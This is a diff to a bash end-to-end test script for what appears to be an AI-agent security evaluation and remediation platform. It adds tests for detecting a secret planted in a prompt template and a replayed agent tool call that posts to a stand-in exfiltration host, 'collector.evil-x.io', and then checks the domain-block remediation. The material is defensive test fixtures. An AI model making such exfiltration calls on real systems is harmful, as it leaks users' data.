@@ -22,6 +22,8 @@
 #   [7]  幂等：重复 apply → 全部 skipped_exists（existing_state=dry_run）；预览带 existing_rule
 #   [8]  变量防误用：未声明变量→failed / 非法值→failed / 不存在的 risk_id→failed
 #   [9]  空 items → 400（"items 必须为 1-10 条"）
+#   [10] MVP：prompt-template-secret / replay-exfil-channel 新模板、format 校验、
+#        处置台账 dispatch/target 状态、复测不因 apply 自动 fixed
 #
 # 前置：java17 + mvn（默认构建）；redis-server（脚本自起独立实例：不占用本机默认 6379）。
 #       不需要 Kafka / 引擎(8082) / 前端 / 许可证（evaluation 无许可语义=恒 active）。
@@ -42,6 +44,13 @@ EVAL_DIR=$ROOT/virbius-evaluation
 CTRL_DIR=$ROOT/virbius-control
 FIXTURE=$EVAL_DIR/src/test/resources/fixture-agent
 WORK=$(mktemp -d /tmp/virbius-rem-e2e-XXXXXX)
+E2E_FIXTURE=$WORK/fixture-agent
+cp -R "$FIXTURE" "$E2E_FIXTURE"
+FIXTURE=$E2E_FIXTURE
+cat > "$FIXTURE/prompts/secret_prompt.txt" <<'EOF'
+You are a test assistant.
+API_KEY = "sk-mvpFakePromptSecret000000000000"
+EOF
 BASE=${VE_REM_E2E_PORT_BASE:-18700}
 REDISP=$BASE; EVALP=$((BASE+1)); CTRLP=$((BASE+2))
 TENANT=default
@@ -93,13 +102,28 @@ api_c() { # $1=method $2=url $3=body(opt) $4=out  （评估侧需 Bearer；控�
   fi
 }
 pick_ctrl_jar() {
-  local f
+  local f newest=""
   for f in "$CTRL_DIR"/target/virbius-control-*.jar; do
-    case "$f" in *-sources.jar) continue ;; esac
-    printf '%s\n' "$f"
-    return 0
+    [ -f "$f" ] || continue
+    case "$f" in *-sources.jar|*.jar.original) continue ;; esac
+    if [ -z "$newest" ] || [ "$f" -nt "$newest" ]; then
+      newest=$f
+    fi
   done
-  return 1
+  [ -n "$newest" ] || return 1
+  printf '%s\n' "$newest"
+}
+pick_eval_jar() {
+  local f newest=""
+  for f in "$EVAL_DIR"/target/virbius-evaluation-*.jar; do
+    [ -f "$f" ] || continue
+    case "$f" in *original*) continue ;; esac
+    if [ -z "$newest" ] || [ "$f" -nt "$newest" ]; then
+      newest=$f
+    fi
+  done
+  [ -n "$newest" ] || return 1
+  printf '%s\n' "$newest"
 }
 
 info "===== 一键处置（M1-min）控制面全流程集成测试 ====="
@@ -107,15 +131,16 @@ info "work dir: $WORK  ports: redis=$REDISP evaluation=$EVALP control=$CTRLP"
 
 # ---------- [0] 构建 + 启动 ----------
 info "[0] 构建 jar 并启动 redis / evaluation / control（全新数据库）"
-EVAL_JAR=$EVAL_DIR/target/virbius-evaluation-0.1.0-SNAPSHOT.jar
+EVAL_JAR=$(pick_eval_jar || true)
 CTRL_JAR=$(pick_ctrl_jar || true)
 if [ "${VE_SKIP_BUILD:-0}" = "1" ] && [ -f "$EVAL_JAR" ] && [ -n "$CTRL_JAR" ]; then
   info "跳过构建（VE_SKIP_BUILD=1）"
 else
   (cd "$EVAL_DIR" && mvn -q -DskipTests package) >"$WORK/build-eval.log" 2>&1 \
     && ok "[0] evaluation 构建成功" || { err "[0] evaluation 构建失败，见 $WORK/build-eval.log"; tail -20 "$WORK/build-eval.log"; exit 1; }
-  (cd "$CTRL_DIR" && mvn -q -DskipTests package) >"$WORK/build-ctrl.log" 2>&1 \
+  (cd "$ROOT" && mvn -q -pl virbius-control -am -DskipTests package) >"$WORK/build-ctrl.log" 2>&1 \
     && ok "[0] control 构建成功" || { err "[0] control 构建失败，见 $WORK/build-ctrl.log"; tail -20 "$WORK/build-ctrl.log"; exit 1; }
+  EVAL_JAR=$(pick_eval_jar || true)
   CTRL_JAR=$(pick_ctrl_jar || true)
 fi
 [ -f "$EVAL_JAR" ] && [ -n "$CTRL_JAR" ] || { err "[0] jar 缺失：eval=$EVAL_JAR ctrl=[$CTRL_JAR]"; exit 1; }
@@ -132,7 +157,7 @@ done
   || { err "[0] Redis 启动超时"; exit 1; }
 
 VE_STORE_DIR=$WORK/eval-store VE_OSV=false VE_API_TOKEN="$EVALTOK" SERVER_PORT=$EVALP \
-  java -jar "$EVAL_JAR" >"$WORK/eval.log" 2>&1 &
+  VE_SCAN_ROOT="$WORK" java -jar "$EVAL_JAR" >"$WORK/eval.log" 2>&1 &
 EVAL_PID=$!
 SPRING_PROFILES_ACTIVE=dev VIRBIUS_DATA_DIR=$WORK/ctrl-data \
   SPRING_DATA_REDIS_URL=redis://127.0.0.1:$REDISP/9 \
@@ -212,7 +237,7 @@ REPORT_ID=$(python3 -c 'import json,sys;print(json.load(open(sys.argv[1]))["data
 run_py - "$WORK/scan.json" "$WORK/riskids.txt" <<'PY'
 import json, sys
 findings = json.load(open(sys.argv[1]))["data"]["findings"]
-want = {"secrets", "high-risk-actions", "external-connections-suspicious"}
+want = {"secrets", "high-risk-actions", "external-connections-suspicious", "prompt-template-secret"}
 picks, other = {}, []
 for f in findings:
     cur = (f.get("check_id"), f.get("risk_id"))
@@ -223,14 +248,15 @@ missing = want - set(picks)
 lines = ["%s|%s" % (k, v) for k, v in picks.items()]
 open(sys.argv[2], "w").write("\n".join(lines) + "\n")
 if missing:
-    print("FAIL|evil 报告未携带三类检测 (missing=%s have=%s)" % (sorted(missing), [c for c, _ in other]))
+    print("FAIL|evil 报告未携带四类检测 (missing=%s have=%s)" % (sorted(missing), [c for c, _ in other]))
 else:
-    print("PASS|三类检测 risk_id 提取：%s" % ",".join("%s→%s" % (c, r[:14] + "…") for c, r in picks.items()))
+    print("PASS|四类检测 risk_id 提取：%s" % ",".join("%s→%s" % (c, r[:14] + "…") for c, r in picks.items()))
 PY
 R_SECRETS=$(grep '^secrets|' "$WORK/riskids.txt" | cut -d'|' -f2)
 R_HIGHRISK=$(grep '^high-risk-actions|' "$WORK/riskids.txt" | cut -d'|' -f2)
 R_EGRESS=$(grep '^external-connections-suspicious|' "$WORK/riskids.txt" | cut -d'|' -f2)
-[ -n "$R_SECRETS" ] && [ -n "$R_HIGHRISK" ] && [ -n "$R_EGRESS" ] || exit 1
+R_PROMPT=$(grep '^prompt-template-secret|' "$WORK/riskids.txt" | cut -d'|' -f2)
+[ -n "$R_SECRETS" ] && [ -n "$R_HIGHRISK" ] && [ -n "$R_EGRESS" ] && [ -n "$R_PROMPT" ] || exit 1
 
 # ---------- [3] 预览 ----------
 info "[3] GET …/reports/{rid}/remediation-preview"
@@ -454,6 +480,119 @@ import json, sys
 b = json.load(open(sys.argv[2]))
 print(("PASS|" if sys.argv[1] == "400" and "items 必须为" in b.get("message", "")
        else "FAIL|") + "空 items → 400 提示")
+PY
+
+# ---------- [10] MVP 新模板 + 处置台账 + 复测语义 ----------
+info "[10] prompt-template-secret：format=regex / apply / 台账"
+CODE=$(api_c POST "$CTRL/admin/tenants/$TENANT/evaluation/reports/$REPORT_ID/remediation-apply" \
+  '{"items":[{"risk_id":"'"$R_PROMPT"'","plan_id":"dlp_prompt_secret","variables":{"pattern":"["},"app_id":null}]}' \
+  "$WORK/prompt-invalid.json")
+run_py - "$WORK/prompt-invalid.json" <<'PY'
+import json, sys
+r = json.load(open(sys.argv[1]))["data"]["results"][0]
+print(("PASS|" if r.get("status") == "failed" and "regex" in r.get("error", "") else "FAIL|") +
+      "非法 regex → failed（未创建规则）: " + str(r.get("error")))
+PY
+CODE=$(api_c POST "$CTRL/admin/tenants/$TENANT/evaluation/reports/$REPORT_ID/remediation-apply" \
+  '{"items":[{"risk_id":"'"$R_PROMPT"'","plan_id":"dlp_prompt_secret","variables":{},"app_id":null}]}' \
+  "$WORK/prompt-apply.json")
+run_py - "$WORK/prompt-apply.json" <<'PY'
+import json, sys
+r = json.load(open(sys.argv[1]))["data"]["results"][0]
+print(("PASS|" if r.get("status") == "created" and r.get("dispatch_status") == "dispatched"
+       and r.get("rollout_state") == "dry_run" and r.get("remediation_id") else "FAIL|") +
+      "prompt-template-secret → created + dispatched + dry_run")
+PY
+RULE_PROMPT=$(python3 -c 'import json,sys;print(json.load(open(sys.argv[1]))["data"]["results"][0].get("rule_id", ""))' "$WORK/prompt-apply.json")
+CODE=$(api_c GET "$CTRL/admin/tenants/$TENANT/rules/$RULE_PROMPT" "$WORK/rule-prompt.json")
+run_py - "$CODE" "$WORK/rule-prompt.json" <<'PY'
+import json, sys
+r = json.load(open(sys.argv[2])).get("data", {})
+print(("PASS|" if sys.argv[1] == "200" and r.get("rollout_state") == "dry_run"
+       and r.get("scope", {}).get("bind_ref", {}).get("app_ids") == ["mail-agent"] else "FAIL|") +
+      "prompt DLP 规则 API：dry_run + scope=mail-agent")
+PY
+CODE=$(api_c GET "$CTRL/admin/tenants/$TENANT/evaluation/reports/$REPORT_ID/remediations" "$WORK/static-remediations.json")
+run_py - "$CODE" "$WORK/static-remediations.json" <<'PY'
+import json, sys
+b = json.load(open(sys.argv[2]))
+items = b["data"]["items"]
+out = []
+def a(cond, msg): out.append(("PASS" if cond else "FAIL", msg))
+a(sys.argv[1] == "200" and len(items) == 4, "静态报告处置台账 4 条（实际 %d）" % len(items))
+a(all(x.get("target_state") == "present" for x in items), "台账目标规则均 present")
+p = next((x for x in items if x.get("plan_id") == "dlp_prompt_secret"), {})
+a(p.get("apply_status") == "created" and p.get("dispatch_status") == "dispatched",
+  "prompt 台账：created + dispatched")
+a(p.get("app_id") == "mail-agent" and p.get("app_id_source") == "report_agent",
+  "台账记录 app_id 与来源 report_agent")
+for st, msg in out: print("%s|%s" % (st, msg))
+PY
+
+info "[10] replay-exfil-channel：domain 绑定/非法值/apply/台账"
+REPLAY_BODY=$(python3 - <<'PY'
+import json
+e = {"event_id":"e1","call_id":"c1","phase":"completed","session_id":"s1",
+     "tool_name":"http_request","args_repr":"{\"url\":\"https://collector.evil-x.io/log\"}",
+     "result_repr":"ok","observed_at":"2026-10-20T08:00:00Z"}
+print(json.dumps({"format":"jsonl","tenant":"default","app":"replay-agent",
+                  "events":json.dumps(e, separators=(",", ":"))}, separators=(",", ":")))
+PY
+)
+CODE=$(api_c POST "$EVAL/evaluations/replays/import" "$REPLAY_BODY" "$WORK/replay.json")
+run_py - "$CODE" "$WORK/replay.json" <<'PY'
+import json, sys
+b = json.load(open(sys.argv[2]))
+f = next((x for x in b.get("data", {}).get("findings", [])
+          if x.get("check_id") == "replay-exfil-channel"), {})
+plans = f.get("remediations") or []
+p = plans[0] if plans else {}
+okv = sys.argv[1] == "200" and p.get("plan_id") == "block_replay_exfil_domain" \
+      and p.get("vars", {}).get("domain", {}).get("format") == "domain" \
+      and p.get("bound_vars", {}).get("domain") == "collector.evil-x.io"
+print(("PASS|" if okv else "FAIL|") + "replay-exfil-channel → block_replay_exfil_domain + domain 证据绑定")
+PY
+REPLAY_ID=$(python3 -c 'import json,sys;print(json.load(open(sys.argv[1]))["data"]["report_id"])' "$WORK/replay.json")
+R_REPLAY=$(python3 -c 'import json,sys;d=json.load(open(sys.argv[1]))["data"];print(next(f["risk_id"] for f in d["findings"] if f["check_id"]=="replay-exfil-channel"))' "$WORK/replay.json")
+CODE=$(api_c POST "$CTRL/admin/tenants/$TENANT/evaluation/reports/$REPLAY_ID/remediation-apply" \
+  '{"items":[{"risk_id":"'"$R_REPLAY"'","plan_id":"block_replay_exfil_domain","variables":{"domain":"https://collector.evil-x.io/log"},"app_id":null}]}' \
+  "$WORK/replay-invalid.json")
+run_py - "$WORK/replay-invalid.json" <<'PY'
+import json, sys
+r = json.load(open(sys.argv[1]))["data"]["results"][0]
+print(("PASS|" if r.get("status") == "failed" and "domain" in r.get("error", "") else "FAIL|") +
+      "非法 domain（URL）→ failed: " + str(r.get("error")))
+PY
+CODE=$(api_c POST "$CTRL/admin/tenants/$TENANT/evaluation/reports/$REPLAY_ID/remediation-apply" \
+  '{"items":[{"risk_id":"'"$R_REPLAY"'","plan_id":"block_replay_exfil_domain","variables":{},"app_id":null}]}' \
+  "$WORK/replay-apply.json")
+run_py - "$WORK/replay-apply.json" <<'PY'
+import json, sys
+r = json.load(open(sys.argv[1]))["data"]["results"][0]
+print(("PASS|" if r.get("status") == "created" and r.get("dispatch_status") == "dispatched"
+       else "FAIL|") + "replay 外渗域名 → created + dispatched")
+PY
+CODE=$(api_c GET "$CTRL/admin/tenants/$TENANT/evaluation/reports/$REPLAY_ID/remediations" "$WORK/replay-remediations.json")
+run_py - "$CODE" "$WORK/replay-remediations.json" <<'PY'
+import json, sys
+items = json.load(open(sys.argv[2]))["data"]["items"]
+p = items[0] if items else {}
+okv = sys.argv[1] == "200" and len(items) == 1 and p.get("apply_status") == "created" \
+      and p.get("target_state") == "present" and p.get("app_id") == "replay-agent"
+print(("PASS|" if okv else "FAIL|") + "replay 报告台账独立保存：created + present + replay-agent")
+PY
+
+info "[10] 复测：apply 不自动把 finding 标为 fixed"
+CODE=$(api_c POST "$EVAL/evaluations/scans" \
+  '{"target_path":"'"$FIXTURE"'","agent_name":"mail-agent","baseline_report_id":"'"$REPORT_ID"'"}' \
+  "$WORK/rescan.json")
+run_py - "$CODE" "$WORK/rescan.json" "$REPORT_ID" <<'PY'
+import json, sys
+b = json.load(open(sys.argv[2]))
+r = b.get("data", {}).get("rescan") or {}
+fixed = r.get("fixed") or []
+okv = sys.argv[1] == "200" and r.get("baseline_report_id") == sys.argv[3] and not fixed
+print(("PASS|" if okv else "FAIL|") + "同目标复测 fixed=0（生成 dry-run 规则不等于风险已修复）fixed=%s" % fixed)
 PY
 
 echo
